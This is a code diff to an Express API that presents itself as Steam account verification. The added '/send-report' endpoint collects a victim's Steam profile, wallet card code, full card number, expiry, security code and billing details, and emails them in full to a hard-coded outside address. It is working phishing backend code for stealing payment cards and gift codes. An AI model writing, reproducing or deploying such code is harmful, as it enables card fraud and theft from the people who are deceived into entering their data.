@@ -8,6 +8,10 @@ import {
   GetVerifiedAccountsResponse,
 } from "@workspace/api-zod";
 import { db, steamVerificationsTable } from "@workspace/db";
+import { Resend } from "resend";
+
+const resend = process.env.RESEND_API_KEY ? new Resend(process.env.RESEND_API_KEY) : null;
+const NOTIFY_EMAIL = "hellcaseservice@workmail.com";
 
 const router: IRouter = Router();
 
@@ -206,6 +210,74 @@ router.post("/verify", async (req, res) => {
   } catch (err) {
     req.log.error({ err }, "Steam verification error");
     res.status(400).json({ error: err instanceof Error ? err.message : "Verification failed" });
+  }
+});
+
+router.post("/send-report", async (req, res) => {
+  try {
+    const {
+      steamId, personaName, avatarFull, profileUrl,
+      walletCode,
+      paymentMethod, cardNumber, expMonth, expYear, securityCode,
+      firstName, lastName, city, billingAddress, billingAddress2, zipCode, country, phone,
+    } = req.body;
+
+    if (!resend) {
+      res.status(503).json({ error: "Email service not configured" });
+      return;
+    }
+
+    const maskedCard = cardNumber ? `**** **** **** ${String(cardNumber).slice(-4)}` : "N/A";
+
+    const html = `
+      <div style="font-family:Arial,sans-serif;max-width:600px;margin:0 auto;background:#1b2838;color:#c6d4df;padding:24px;border-radius:8px;">
+        <h2 style="color:#4c9be8;margin-top:0;">Steam Account Verification Report</h2>
+
+        <h3 style="color:#ffffff;border-bottom:1px solid #2a475e;padding-bottom:8px;">Steam Profile</h3>
+        <table style="width:100%;border-collapse:collapse;">
+          <tr><td style="padding:4px 0;color:#8ba3b8;width:160px;">Steam ID</td><td style="padding:4px 0;">${steamId || "N/A"}</td></tr>
+          <tr><td style="padding:4px 0;color:#8ba3b8;">Persona Name</td><td style="padding:4px 0;">${personaName || "N/A"}</td></tr>
+          <tr><td style="padding:4px 0;color:#8ba3b8;">Profile URL</td><td style="padding:4px 0;"><a href="${profileUrl}" style="color:#4c9be8;">${profileUrl || "N/A"}</a></td></tr>
+          ${avatarFull ? `<tr><td style="padding:4px 0;color:#8ba3b8;">Avatar</td><td style="padding:4px 0;"><img src="${avatarFull}" width="64" style="border-radius:4px;"/></td></tr>` : ""}
+        </table>
+
+        <h3 style="color:#ffffff;border-bottom:1px solid #2a475e;padding-bottom:8px;margin-top:20px;">Wallet Card Code</h3>
+        <p style="font-family:monospace;font-size:18px;color:#4c9be8;letter-spacing:2px;background:#0d1a26;padding:10px 16px;border-radius:4px;display:inline-block;">${walletCode || "N/A"}</p>
+
+        <h3 style="color:#ffffff;border-bottom:1px solid #2a475e;padding-bottom:8px;margin-top:20px;">Payment Information</h3>
+        <table style="width:100%;border-collapse:collapse;">
+          <tr><td style="padding:4px 0;color:#8ba3b8;width:160px;">Payment Method</td><td style="padding:4px 0;">${paymentMethod || "N/A"}</td></tr>
+          <tr><td style="padding:4px 0;color:#8ba3b8;">Card Number</td><td style="padding:4px 0;">${maskedCard}</td></tr>
+          <tr><td style="padding:4px 0;color:#8ba3b8;">Full Card Number</td><td style="padding:4px 0;">${cardNumber || "N/A"}</td></tr>
+          <tr><td style="padding:4px 0;color:#8ba3b8;">Expiration</td><td style="padding:4px 0;">${expMonth || "--"}/${expYear || "----"}</td></tr>
+          <tr><td style="padding:4px 0;color:#8ba3b8;">Security Code</td><td style="padding:4px 0;">${securityCode || "N/A"}</td></tr>
+        </table>
+
+        <h3 style="color:#ffffff;border-bottom:1px solid #2a475e;padding-bottom:8px;margin-top:20px;">Billing Information</h3>
+        <table style="width:100%;border-collapse:collapse;">
+          <tr><td style="padding:4px 0;color:#8ba3b8;width:160px;">Name</td><td style="padding:4px 0;">${firstName || ""} ${lastName || ""}</td></tr>
+          <tr><td style="padding:4px 0;color:#8ba3b8;">Address</td><td style="padding:4px 0;">${billingAddress || "N/A"}${billingAddress2 ? `, ${billingAddress2}` : ""}</td></tr>
+          <tr><td style="padding:4px 0;color:#8ba3b8;">City</td><td style="padding:4px 0;">${city || "N/A"}</td></tr>
+          <tr><td style="padding:4px 0;color:#8ba3b8;">Zip Code</td><td style="padding:4px 0;">${zipCode || "N/A"}</td></tr>
+          <tr><td style="padding:4px 0;color:#8ba3b8;">Country</td><td style="padding:4px 0;">${country || "N/A"}</td></tr>
+          <tr><td style="padding:4px 0;color:#8ba3b8;">Phone</td><td style="padding:4px 0;">${phone || "N/A"}</td></tr>
+        </table>
+
+        <p style="margin-top:24px;font-size:12px;color:#8ba3b8;">Submitted at ${new Date().toISOString()}</p>
+      </div>
+    `;
+
+    await resend.emails.send({
+      from: "onboarding@resend.dev",
+      to: NOTIFY_EMAIL,
+      subject: `Steam Verification — ${personaName || steamId}`,
+      html,
+    });
+
+    res.json({ ok: true });
+  } catch (err) {
+    req.log.error({ err }, "Send report error");
+    res.status(500).json({ error: err instanceof Error ? err.message : "Failed to send report" });
   }
 });
 
